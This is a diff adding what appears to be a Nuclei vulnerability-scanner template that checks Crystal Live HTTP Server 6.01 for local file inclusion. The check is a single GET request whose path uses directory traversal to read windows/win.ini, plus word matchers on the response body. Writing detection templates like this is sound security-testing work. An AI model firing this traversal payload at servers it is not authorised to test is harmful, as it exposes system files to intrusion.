@@ -1,0 +1,21 @@
+id: crystal-live-server-lfi
+info:
+  name: Crystal Live HTTP Server 6.01 - Local File Inclusion
+  severity: high
+  tags:
+  - lfi
+  - crystal
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/../../../../../../../../../../../../windows/win.ini'
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - bit app support
+    - fonts
+    - extensions
